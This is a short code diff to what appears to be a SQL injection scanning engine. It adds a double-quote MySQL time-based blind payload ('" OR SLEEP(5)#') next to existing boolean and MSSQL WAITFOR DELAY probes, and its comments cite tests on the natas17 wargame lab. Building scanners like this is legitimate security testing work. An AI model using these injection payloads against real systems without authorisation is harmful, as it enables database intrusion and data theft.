@@ -255,6 +255,13 @@ class SQLiEngine(BaseEngine):
         ("2 AND 1=2", "数值布尔假(AND,基线上)"),
         ("1 AND 1=1", "数值布尔真(AND,基线下)"),
         ("1 AND 1=2", "数值布尔假(AND,基线下)"),
+        # R16as(2026-12-20, natas-17 双引号闭合形态 MISS 实证)：双引号 OR 时间探针。
+        # 靶侧取证（natas17）：`username=" OR SLEEP(5)#` 两次实测挂死 20.9s/21.5s（status=0 超时形态），
+        # 而旧载荷表 `" AND SLEEP` 双引号族 0 变体 ⇒ 引擎两轮扫描全表无差异（identify MySQL 后仍 0 findings）。
+        # 位置约束：standard 档 payload_limit=10 ⇒ 必须落在 COMMON 前 10 条内才能活过 _get_payloads_for_db
+        # 的 unique[:max_count] 截断（实测放在 SLEEP 对之后 = index 10 恰被切掉），且 select_fast_fail_probes
+        # 的 time_probes[:2] 才能选到它（MySQL 方言 SLEEP 族排序 0 优先于 WAITFOR）。
+        ('" OR SLEEP(5)#', "MySQL时间盲注(双引号闭合)"),
         # Directly errors on numeric parameters (body is empty), stacked form tested +5.3s stable reproduction
         ("1;WAITFOR DELAY '0:0:5'--", "MSSQL堆叠时间(数值参数)"),
         ("1;WAITFOR DELAY '0:0:0'--", "MSSQL堆叠时间对照"),
